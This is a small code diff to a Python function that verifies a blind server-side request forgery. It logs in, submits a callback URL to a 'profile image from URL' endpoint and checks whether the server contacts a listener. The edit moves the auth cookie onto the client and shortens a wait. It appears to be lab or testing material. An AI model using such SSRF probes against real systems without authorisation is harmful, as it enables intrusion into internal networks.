@@ -33,14 +33,14 @@ def verify_blind_ssrf(base_url: str, email: str, password: str, run_id: str = "R
         auth_token = login.json()["authentication"]["token"]
 
         # 3. trigger the vulnerable "profile image from URL" feature
+        client._client.cookies.set("token", auth_token)
         r3 = client.request(
             "POST", f"{base_url}/profile/image/url",
             data={"imageUrl": callback},
-            cookies={"token": auth_token},
         )
         print("IMAGE:", r3.status_code, r3.text[:300])
 
-        time.sleep(5)  # give the server more time
+        time.sleep(2)  # give the server time to make its own outbound request
         confirmed = listener.received(token)
     finally:
         listener.stop()
